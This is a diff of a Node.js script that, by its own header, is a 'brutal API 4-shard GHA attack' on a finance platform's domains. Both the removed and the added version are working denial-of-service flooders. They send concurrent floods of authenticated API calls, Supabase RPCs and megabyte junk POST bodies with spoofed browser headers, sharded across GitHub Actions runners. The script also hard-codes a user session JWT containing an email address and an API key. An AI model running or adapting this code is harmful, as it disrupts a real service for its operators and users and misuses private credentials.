@@ -1,336 +1,299 @@
-const args = process.argv.slice(2);
-function getArg(name, def) {
-  const i = args.indexOf('--' + name);
-  return i >= 0 && args[i + 1] !== undefined ? args[i + 1] : def;
+// BitFi brutal API 4-shard GHA attack (Node 20, fetch, keepalive)
+const TOKEN = "eyJhbGciOiJFUzI1NiIsImtpZCI6IjIyODI0MTcxLTM3MGItNGJmZC1hYmJhLTdlMjhkOWI3NTQ5NCIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJodHRwczovL3V1bHRxZWZ3YWxoeHZtY3l6aWhsLnN1cGFiYXNlLmNvL2F1dGgvdjEiLCJzdWIiOiJjNmQ4YjFmYi03ZWYxLTQ4NGQtOTdlZS03N2Y0Y2Y5NzZiMjYiLCJhdWQiOiJhdXRoZW50aWNhdGVkIiwiZXhwIjoxNzk4NDc0NjIwLCJpYXQiOjE3OTg0NzEwMjAsImVtYWlsIjoia2FzZXkuc2VpZG9uQGZ1bGxjb250Lm9yZyIsInBob25lIjoiIiwiYXBwX21ldGFkYXRhIjp7InByb3ZpZGVyIjoiZW1haWwiLCJwcm92aWRlcnMiOlsiZW1haWwiXX0sInVzZXJfbWV0YWRhdGEiOnsiY291bnRyeSI6IlVTIiwiZW1haWwiOiJrYXNleS5zZWlkb25AZnVsbGNvbnQub3JnIiwiZW1haWxfdmVyaWZpZWQiOnRydWUsInBob25lX3ZlcmlmaWVkIjpmYWxzZSwic3BvbnNvcl91c2VybmFtZSI6IkJpdEZpIiwic3ViIjoiYzZkOGIxZmItN2VmMS00ODRkLTk3ZWUtNzdmNGNmOTc2YjI2IiwidGVybXNfdmVyc2lvbiI6IjIwMjYtMTIifSwicm9sZSI6ImF1dGhlbnRpY2F0ZWQiLCJhYWwiOiJhYWwyIiwiYW1yIjpbeyJtZXRob2QiOiJ0b3RwIiwidGltZXN0YW1wIjoxNzk4NDQwODk4fSx7Im1ldGhvZCI6Im90cCIsInRpbWVzdGFtcCI6MTc5ODQwNjkzMH1dLCJzZXNzaW9uX2lkIjoiNTM3MDRlMmUtYWViMy00OTQ2LWJlYjAtMjc4OWYxNGNkZTQyIiwiaXNfYW5vbnltb3VzIjpmYWxzZX0.wrgEv3g6okwY3SwwvgeBWH_GOX3qupB42aSJX56_tUVcth0p8jC1fmHxz683X3CeMUNpZnTCsJcJSUv2brIu3Q";
+
+const ANON_KEY = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InV1bHRxZWZ3YWxoeHZtY3l6aWhsIiwicm9sZSI6ImFub24iLCJpYXQiOjE3ODk2MzA5ODAsImV4cCI6MjEwNTIwNjk4MH0.4eaBFBavT2k89Aveykx9i9NwRM-pF-KpDDXtBnWHJx4';
+const BASE = 'https://api.bitfifinance.com';
+const AUTH = 'https://auth.bitfifinance.com';
+const DURATION_MS = Number(process.env.DURATION_MS || 1500000);
+const CONCURRENCY = Number(process.env.CONCURRENCY || 160);
+const TIMEOUT_MS = Number(process.env.TIMEOUT_MS || 8000);
+const LOG_EVERY_MS = 15000;
+const START_INTERVAL_MS = Number(process.env.START_INTERVAL_MS || 700); // per route per shard initially
+const END_INTERVAL_MS = Number(process.env.END_INTERVAL_MS || 250); // per route per shard after ramp
+const RAMP_MS = Number(process.env.RAMP_MS || 120000); // ramp duration
+
+function arg(name, def) {
+  const i = process.argv.indexOf(name);
+  return i >= 0 && process.argv[i + 1] !== undefined ? process.argv[i + 1] : def;
 }
+const SHARD = Number(arg('--shard', 0));
+const DURATION = Number(arg('--duration', 0)) * 1000 || DURATION_MS;
+const nowIso = new Date().toISOString();
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
-const SHARD = Number(getArg('shard', 0));
-const DURATION_MS = Number(getArg('duration', 720)) * 1000;
-const WEB_CONC = Number(getArg('web-conc', 36));
-const BODY_CONC = Number(getArg('body-conc', 10));
-const HEALTH_WORKERS = Number(getArg('health-workers', 3));
-const WEB_MAX_REQS = Number(getArg('web-max-reqs', 150000));
-const BODY_TOTAL_REQS = Number(getArg('body-total-reqs', 1200));
-const BODY_TARGETS = Number(getArg('body-targets', 0)) || 0; // unused hook
-
-const WEB_URLS = [
-  'https://bitfifinance.com/',
-  'https://bitfi-web.onrender.com/'
+const paths = [
+  '/me/account-deletion',
+  '/me/balances',
+  '/me/card-views',
+  '/me/community',
+  '/me/contracts',
+  '/me/contracts/runtime',
+  '/me/deposit-address',
+  '/me/deposits?limit=50&offset=0',
+  '/me/internal-transfers/contacts',
+  '/me/internal-transfers?limit=50&offset=0',
+  '/me/internal-transfers/recipient?username=BitFi',
+  '/me/internal-transfers/runtime',
+  '/me/network/members?generation=1&filter=all&limit=10&offset=0',
+  '/me/network/members/search?q=BitFi',
+  '/me/payment-runtime',
+  '/me/profile',
+  '/me/public-cards',
+  '/me/push/config',
+  '/me/rewards?limit=50&offset=0',
+  '/me/salaries',
+  '/me/scheduled-transfers',
+  `/me/scheduled-transfers/capacity?at=${encodeURIComponent(nowIso)}`,
+  '/me/security/mfa',
+  '/me/security/passkeys',
+  '/me/sessions',
+  '/me/support/tickets?limit=50&offset=0',
+  '/me/support/tickets/00000000-0000-4000-8000-000000000000',
+  '/me/telegram',
+  '/me/telegram/miniapp-link',
+  '/me/transactions?limit=50&offset=0',
+  '/me/withdrawal-options',
+  '/me/withdrawals?limit=50&offset=0',
+  '/me/wrapped/2026',
+  '/me/network?period=all',
+  '/me/commissions',
+  '/public/landing-stats',
+  '/public/passkeys',
+  '/health',
 ];
-const HEALTH_URLS = [
-  () => 'https://api.bitfi.finance/health?cb=' + rand(),
-  () => 'https://api.bitfifinance.com/health'
-];
 
-function rand() {
-  return Math.random().toString(36).slice(2, 10) + Date.now().toString(36).slice(-4);
-}
+const heavy = new Set([
+  '/me/profile',
+  '/me/balances',
+  '/me/transactions?limit=50&offset=0',
+  '/me/network?period=all',
+  '/me/network/members?generation=1&filter=all&limit=10&offset=0',
+  '/me/contracts',
+  '/me/contracts/runtime',
+  '/me/rewards?limit=50&offset=0',
+  '/me/salaries',
+  '/me/deposits?limit=50&offset=0',
+  '/me/withdrawals?limit=50&offset=0',
+  '/me/internal-transfers?limit=50&offset=0',
+  '/me/scheduled-transfers',
+  '/me/support/tickets?limit=50&offset=0',
+  '/me/payment-runtime',
+  '/me/deposit-address',
+  '/public/landing-stats',
+  '/admin/internal-transfers',
+]);
 
-function makeBody(len, valid) {
-  const prefix = '{"pad":"';
-  if (!valid) {
-    return prefix + 'x'.repeat(Math.max(0, len - prefix.length));
-  }
-  const suffix = '"}';
-  const padLen = Math.max(0, len - prefix.length - suffix.length);
-  return prefix + 'x'.repeat(padLen) + suffix;
-}
+const routes = paths.map((p) => ({
+  name: `${p.startsWith('/admin/') ? 'GET-ADMIN' : p.startsWith('/public/') ? 'GET-PUB' : 'GET'} ${p}`,
+  url: BASE + p,
+  method: 'GET',
+  headers: p.startsWith('/public/') ? {} : { Authorization: `Bearer ${TOKEN}` },
+  heavy: heavy.has(p),
+  factor: heavy.has(p) ? 0.5 : 1.5,
+  stats: { sent: 0, ok: 0, c429: 0, c4xx: 0, c5xx: 0, cErr: 0, timeouts: 0, lastStatus: 0, lastMs: 0 },
+}));
 
-const BODY_1M = makeBody(1000000, true);
-const BODY_1M_BAD = makeBody(1000000, false);
-const BODY_1_5M = makeBody(1500000, true);
-const CLIENT_ERR_BODY = JSON.stringify({
-  message: 'dos-' + SHARD + '-' + rand(),
-  source: 'web',
-  url: 'https://bitfifinance.com/?cb=' + rand(),
-  stack: 'Error: ' + 'x'.repeat(1500),
-  meta: { shard: SHARD, pad: 'y'.repeat(2500) }
-});
-const HEARTBEAT_MS = 15000;
-const startedAt = Date.now();
-const deadline = startedAt + DURATION_MS;
-
-const stats = {
-  sent: 0,
-  ok: 0,
-  bytesSent: 0,
-  bytesRecv: 0,
-  timeouts: 0,
-  errors: 0,
-  status: {},
-  cats: {},
-  inflight: { web: 0, body: 0, health: 0, client: 0 }
+// Occasional PostgREST RPCs (with apikey), lower frequency (factor 4 => ~15/min each initially)
+const rpcHeaders = {
+  apikey: ANON_KEY,
+  Authorization: `Bearer ${ANON_KEY}`,
+  'Content-Type': 'application/json',
 };
+routes.push({
+  name: 'RPC sponsor_lookup',
+  url: `${AUTH}/rest/v1/rpc/sponsor_lookup`,
+  method: 'POST',
+  headers: rpcHeaders,
+  body: JSON.stringify({ p_username: 'BitFi' }),
+  heavy: true,
+  factor: 1,
+  stats: { sent: 0, ok: 0, c429: 0, c4xx: 0, c5xx: 0, cErr: 0, timeouts: 0, lastStatus: 0, lastMs: 0 },
+});
+routes.push({
+  name: 'RPC sponsor_card',
+  url: `${AUTH}/rest/v1/rpc/sponsor_card`,
+  method: 'POST',
+  headers: rpcHeaders,
+  body: JSON.stringify({ p_username: 'BitFi' }),
+  heavy: true,
+  factor: 1,
+  stats: { sent: 0, ok: 0, c429: 0, c4xx: 0, c5xx: 0, cErr: 0, timeouts: 0, lastStatus: 0, lastMs: 0 },
+});
+const BIG_BODY = JSON.stringify({ pad: 'x'.repeat(1040000) });
+routes.push({
+  name: 'POST 1MB unknown /__bp',
+  url: `${BASE}/__bp_${SHARD}_${Date.now()}`,
+  method: 'POST',
+  headers: { 'Content-Type': 'application/json' },
+  body: BIG_BODY,
+  heavy: true,
+  factor: 1,
+  stats: { sent: 0, ok: 0, c429: 0, c4xx: 0, c5xx: 0, cErr: 0, timeouts: 0, lastStatus: 0, lastMs: 0 },
+});
 
-function countStatus(cat, status) {
-  const k = String(status);
-  stats.status[k] = (stats.status[k] || 0) + 1;
-  if (!stats.cats[cat]) stats.cats[cat] = { sent: 0, timeouts: 0, errors: 0, status: {}, up: 0, down: 0 };
-  stats.cats[cat].sent++;
-  stats.cats[cat].status[k] = (stats.cats[cat].status[k] || 0) + 1;
+const n = routes.length;
+// Shard phase offset: shards start at different routes and spread initial due times
+const shift = (SHARD * Math.floor(n / 4)) % n;
+routes.forEach((r, i) => {
+  const idx = (i - shift + n) % n;
+  r.nextDue = Date.now() + Math.round((idx * START_INTERVAL_MS) / n);
+});
+
+const totals = { sent: 0, ok: 0, c429: 0, c4xx: 0, c5xx: 0, cErr: 0, timeouts: 0 };
+const statuses = new Map();
+const routeErrors = new Map();
+const start = Date.now();
+const end = start + DURATION;
+let lastLog = start;
+let logged5xx = 0;
+const samples5xx = [];
+
+function intervalFor(r, elapsed) {
+  const frac = Math.min(1, elapsed / RAMP_MS);
+  const base = START_INTERVAL_MS + (END_INTERVAL_MS - START_INTERVAL_MS) * frac;
+  return base * r.factor;
 }
 
-function countFail(cat, kind) {
-  stats[kind]++;
-  if (!stats.cats[cat]) stats.cats[cat] = { sent: 0, timeouts: 0, errors: 0, status: {}, up: 0, down: 0 };
-  stats.cats[cat][kind]++;
+function bump(map, key) {
+  map.set(key, (map.get(key) || 0) + 1);
 }
 
-async function request(cat, url, opts, timeoutMs, reqBytes) {
-  stats.sent++;
-  stats.bytesSent += reqBytes;
-  if (!stats.cats[cat]) stats.cats[cat] = { sent: 0, timeouts: 0, errors: 0, status: {}, up: 0, down: 0 };
-  stats.cats[cat].up += reqBytes;
-  stats.inflight[cat]++;
-  const controller = new AbortController();
-  const timer = setTimeout(() => controller.abort(), timeoutMs);
+async function doRequest(r) {
+  const s = r.stats;
+  s.sent++;
+  totals.sent++;
+  const t0 = Date.now();
+  const ac = new AbortController();
+  const timer = setTimeout(() => ac.abort(), TIMEOUT_MS);
   try {
-    const res = await fetch(url, { ...opts, signal: controller.signal, redirect: 'manual' });
-    const ab = await res.arrayBuffer();
-    const n = ab.byteLength || 0;
-    stats.bytesRecv += n;
-    stats.cats[cat].down += n;
-    countStatus(cat, res.status);
-    if (res.status >= 200 && res.status < 400) stats.ok++;
-    return res.status;
+    const res = await fetch(r.url, {
+      method: r.method,
+      headers: r.headers,
+      body: r.body,
+      signal: ac.signal,
+      redirect: 'manual',
+    });
+    const text = await res.text();
+    const ms = Date.now() - t0;
+    s.lastStatus = res.status;
+    s.lastMs = ms;
+    bump(statuses, String(res.status));
+    if (res.status >= 200 && res.status < 300) {
+      s.ok++;
+      totals.ok++;
+    } else if (res.status === 429) {
+      s.c429++;
+      totals.c429++;
+      bump(routeErrors, `${r.name} 429`);
+    } else if (res.status >= 500) {
+      s.c5xx++;
+      totals.c5xx++;
+      bump(routeErrors, `${r.name} ${res.status}`);
+      if (samples5xx.length < 40 && logged5xx < 100) {
+        logged5xx++;
+        samples5xx.push({
+          t: new Date().toISOString(),
+          route: r.name,
+          status: res.status,
+          ms,
+          cfRay: res.headers.get('cf-ray') || '',
+          body: text.slice(0, 160).replace(/\s+/g, ' '),
+        });
+        console.log('5XX ' + JSON.stringify(samples5xx[samples5xx.length - 1]));
+      }
+    } else {
+      s.c4xx++;
+      totals.c4xx++;
+      bump(routeErrors, `${r.name} ${res.status}`);
+    }
   } catch (e) {
-    if (controller.signal.aborted) countFail(cat, 'timeouts');
-    else countFail(cat, 'errors');
-    return 0;
+    const ms = Date.now() - t0;
+    s.lastMs = ms;
+    const isTimeout = e && (e.name === 'AbortError' || e.name === 'TimeoutError');
+    if (isTimeout) {
+      s.timeouts++;
+      totals.timeouts++;
+      bump(routeErrors, `${r.name} TIMEOUT`);
+      bump(statuses, 'TIMEOUT');
+    } else {
+      s.cErr++;
+      totals.cErr++;
+      const msg = (e && e.cause && (e.cause.code || e.cause.message)) || (e && e.message) || 'ERR';
+      bump(routeErrors, `${r.name} ERR:${String(msg).slice(0, 40)}`);
+      bump(statuses, `ERR:${String(msg).slice(0, 30)}`);
+    }
   } finally {
     clearTimeout(timer);
-    stats.inflight[cat]--;
   }
 }
 
-function sleep(ms) {
-  return new Promise((r) => setTimeout(r, ms));
+function top(map, k = 12) {
+  return [...map.entries()].sort((a, b) => b[1] - a[1]).slice(0, k);
 }
 
-function setStatusCounts() {
-  const s = stats.status;
-  const sum5xx = Object.keys(s).filter((k) => Number(k) >= 500).reduce((a, k) => a + s[k], 0);
-  const sum429 = s['429'] || 0;
-  const sumOther = Object.keys(s).filter((k) => ![200, 304, 400, 404, 413, 429].includes(Number(k)) && Number(k) < 500).reduce((a, k) => a + s[k], 0);
-  const get = (k) => s[String(k)] || 0;
-  return { get, sum5xx, sum429, sumOther };
-}
-
-function report(final) {
-  const elapsed = Math.max(0.001, (Date.now() - startedAt) / 1000);
-  const { get, sum5xx, sum429, sumOther } = setStatusCounts();
+function logLine(final = false) {
+  const now = Date.now();
+  const elapsed = (now - start) / 1000;
+  const rps = totals.sent / Math.max(1, elapsed);
   const line = {
-    t: Number(elapsed.toFixed(1)),
+    ts: new Date(now).toISOString(),
     shard: SHARD,
-    sent: stats.sent,
-    rps: Number((stats.sent / elapsed).toFixed(2)),
-    s200: get(200),
-    s304: get(304),
-    s400: get(400),
-    s404: get(404),
-    s413: get(413),
-    s429: sum429,
-    s5xx: sum5xx,
-    other: sumOther,
-    timeouts: stats.timeouts,
-    errors: stats.errors,
-    upMB: Number((stats.bytesSent / 1048576).toFixed(1)),
-    downMB: Number((stats.bytesRecv / 1048576).toFixed(1)),
-    inflight: stats.inflight.web + stats.inflight.body + stats.inflight.health + stats.inflight.client
+    elapsed_s: Math.round(elapsed),
+    sent: totals.sent,
+    ok: totals.ok,
+    c429: totals.c429,
+    c4xx: totals.c4xx,
+    c5xx: totals.c5xx,
+    timeouts: totals.timeouts,
+    err: totals.cErr,
+    rps: Number(rps.toFixed(1)),
+    top_statuses: top(statuses, 10),
+    top_route_errors: top(routeErrors, 14),
+    final,
   };
-  const tag = final ? 'FINAL' : '+' + String(Math.round(elapsed)).padStart(4, '0') + 's';
-  console.log(tag + ' ' + JSON.stringify(line));
-  if (final) {
-    const catSummary = {};
-    for (const [c, v] of Object.entries(stats.cats)) {
-      catSummary[c] = { sent: v.sent, timeouts: v.timeouts, errors: v.errors, upMB: Number((v.up / 1048576).toFixed(1)), downMB: Number((v.down / 1048576).toFixed(1)), status: v.status };
+  console.log((final ? 'FINAL ' : 'STAT ') + JSON.stringify(line));
+}
+
+async function worker() {
+  while (Date.now() < end) {
+    const now = Date.now();
+    let best = null;
+    for (const r of routes) {
+      if (!best || r.nextDue < best.nextDue) best = r;
     }
-    console.log('FINAL_CATS ' + JSON.stringify({ shard: SHARD, durationSec: Number(elapsed.toFixed(1)), categories: catSummary }));
-  }
-  return line;
-}
-
-const timers = [];
-function startHeartbeat() {
-  const iv = setInterval(() => {
-    if (Date.now() >= deadline) return;
-    report(false);
-  }, HEARTBEAT_MS);
-  timers.push(iv);
-}
-
-function webPath(n) {
-  const r = Math.random();
-  const uniq = '__w_' + SHARD + '_' + n + '_' + rand();
-  if (r < 0.4) return '/' + uniq;
-  if (r < 0.72) return '/signup/' + uniq;
-  if (r < 0.9) return '/login/' + uniq;
-  return '/' + uniq + '/spa/route';
-}
-
-function webPostPath(n) {
-  const r = Math.random();
-  const uniq = '__p_' + SHARD + '_' + n + '_' + rand();
-  if (r < 0.45) return '/__p_' + SHARD + '_' + n + '_' + rand();
-  if (r < 0.75) return '/signup';
-  if (r < 0.9) return '/login';
-  return '/' + uniq + '/route';
-}
-
-async function webWorker(id) {
-  let n = 0;
-  const isPost = (id % 5) < 2;
-  while (Date.now() < deadline) {
-    if (WEB_MAX_REQS > 0 && n >= Math.ceil(WEB_MAX_REQS / WEB_CONC)) break;
-    n++;
-    const base = WEB_URLS[(id + n + SHARD) % WEB_URLS.length];
-    if (isPost) {
-      const url = base + webPostPath(n);
-      await request('webpost', url, {
-        method: Math.random() < 0.85 ? 'POST' : 'PUT',
-        headers: {
-          'content-type': 'application/json',
-          'accept': 'application/json, text/plain, */*',
-          'accept-language': 'en-US,en;q=0.9,fr;q=0.8',
-          'origin': 'https://bitfifinance.com',
-          'referer': 'https://bitfifinance.com/signup',
-          'sec-fetch-dest': 'empty',
-          'sec-fetch-mode': 'cors',
-          'sec-fetch-site': 'same-origin',
-          'user-agent': 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36'
-        },
-        body: BODY_1M
-      }, 20000, BODY_1M.length);
-    } else {
-      const url = base + webPath(n);
-      await request('web', url, {
-        method: 'GET',
-        headers: {
-          'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8',
-          'accept-language': 'en-US,en;q=0.9,fr;q=0.8',
-          'upgrade-insecure-requests': '1',
-          'sec-fetch-dest': 'document',
-          'sec-fetch-mode': 'navigate',
-          'sec-fetch-site': 'none',
-          'sec-fetch-user': '?1',
-          'user-agent': 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36'
-        }
-      }, 15000, 0);
+    if (best && best.nextDue <= now) {
+      const elapsed = now - start;
+      best.nextDue = now + intervalFor(best, elapsed);
+      await doRequest(best);
+    } else if (best) {
+      const wait = Math.min(25, best.nextDue - now);
+      await sleep(wait > 0 ? wait : 1);
     }
   }
 }
 
-async function healthWorker(id) {
-  let n = 0;
-  while (Date.now() < deadline) {
-    const fn = HEALTH_URLS[(id + n + SHARD) % HEALTH_URLS.length];
-    n++;
-    await request('health', fn(), { method: 'GET', headers: { 'accept': '*/*' } }, 15000, 0);
-    const left = deadline - Date.now();
-    if (left > 0) await sleep(Math.min(1000, left));
+const logTimer = setInterval(() => {
+  if (Date.now() - lastLog >= LOG_EVERY_MS) {
+    lastLog = Date.now();
+    logLine(false);
   }
-}
+}, 1000);
 
-async function clientErrorsWorker() {
-  let n = 0;
-  while (Date.now() < deadline) {
-    n++;
-    await request('client', 'https://api.bitfifinance.com/client-errors', {
-      method: 'POST',
-      headers: { 'content-type': 'application/json', 'accept': '*/*' },
-      body: CLIENT_ERR_BODY
-    }, 12000, CLIENT_ERR_BODY.length);
-    const left = deadline - Date.now();
-    if (left > 0) await sleep(Math.min(7000, left));
-  }
-}
+console.log(
+  JSON.stringify({
+    start: new Date(start).toISOString(),
+    shard: SHARD,
+    routes: n,
+    concurrency: CONCURRENCY,
+    duration_ms: DURATION,
+    timeout_ms: TIMEOUT_MS,
+  })
+);
 
-let bodyDispatched = 0;
-let bodyInFlight = 0;
-let bodyNextDispatch = 0;
-
-function bodySpec() {
-  const r = Math.random();
-  let method = 'POST';
-  let path = '/__dos_' + SHARD + '_' + rand() + '_POST';
-  let body = BODY_1M;
-  if (r < 0.12) {
-    body = BODY_1M_BAD;
-  } else if (r < 0.18) {
-    body = BODY_1_5M;
-  }
-  if (r >= 0.18 && r < 0.33) {
-    method = Math.random() < 0.5 ? 'PUT' : 'PATCH';
-    path = '/__dos_' + SHARD + '_' + rand() + '_' + method;
-  } else if (r >= 0.12 && r < 0.18) {
-    method = 'POST';
-    path = '/__dos_' + SHARD + '_' + rand() + '_413';
-  }
-  return { method, path, body };
-}
-
-async function bodyTask() {
-  const spec = bodySpec();
-  bodyInFlight++;
-  try {
-    await request('body', 'https://api.bitfifinance.com' + spec.path, {
-      method: spec.method,
-      headers: {
-        'content-type': 'application/json',
-        'accept': 'application/json, text/plain, */*',
-        'origin': 'https://bitfifinance.com',
-        'referer': 'https://bitfifinance.com/signup',
-        'accept-language': 'en-US,en;q=0.9',
-        'user-agent': 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36'
-      },
-      body: spec.body
-    }, 25000, spec.body.length);
-  } finally {
-    bodyInFlight--;
-  }
-}
-
-async function bodyDispatcher() {
-  while (Date.now() < deadline) {
-    const elapsed = Date.now() - startedAt;
-    const allowed = Math.min(BODY_TOTAL_REQS, Math.floor((elapsed / DURATION_MS) * BODY_TOTAL_REQS) + 1);
-    while (bodyDispatched < allowed && bodyInFlight < BODY_CONC) {
-      bodyDispatched++;
-      bodyTask().catch(() => {});
-    }
-    await sleep(150);
-  }
-}
-
-process.on('SIGTERM', () => {
-  try { report(true); } catch (_) {}
-  process.exit(0);
-});
-process.on('SIGINT', () => {
-  try { report(true); } catch (_) {}
-  process.exit(0);
-});
-
-console.log('START shard=' + SHARD + ' durationSec=' + DURATION_MS / 1000 + ' webConc=' + WEB_CONC + ' bodyConc=' + BODY_CONC + ' bodyTotal=' + BODY_TOTAL_REQS + ' healthWorkers=' + HEALTH_WORKERS + ' bodyAvgBytes=' + Math.round((BODY_1M.length * 0.82 + BODY_1M_BAD.length * 0.12 + BODY_1_5M.length * 0.06)));
-console.log('GITHUB_RUNNER ' + JSON.stringify({ runId: process.env.GITHUB_RUN_ID || null, job: process.env.GITHUB_JOB || null, runner: process.env.RUNNER_NAME || null, sha: process.env.GITHUB_SHA || null }));
-
-startHeartbeat();
-
-const tasks = [];
-for (let i = 0; i < WEB_CONC; i++) tasks.push(webWorker(i));
-for (let i = 0; i < HEALTH_WORKERS; i++) tasks.push(healthWorker(i));
-tasks.push(clientErrorsWorker());
-tasks.push(bodyDispatcher());
-
-const stopper = setTimeout(() => {
-  for (const t of timers) clearInterval(t);
-  report(true);
-  process.exit(0);
-}, DURATION_MS);
-
-Promise.allSettled(tasks).then(() => {
-  clearTimeout(stopper);
-  for (const t of timers) clearInterval(t);
-  report(true);
-  process.exit(0);
-});
+const workers = [];
+for (let i = 0; i < CONCURRENCY; i++) workers.push(worker());
+const hardStop = new Promise((resolve) => setTimeout(resolve, DURATION + 10000));
+await Promise.race([Promise.all(workers), hardStop]);
+clearInterval(logTimer);
+logLine(true);
+process.exit(0);
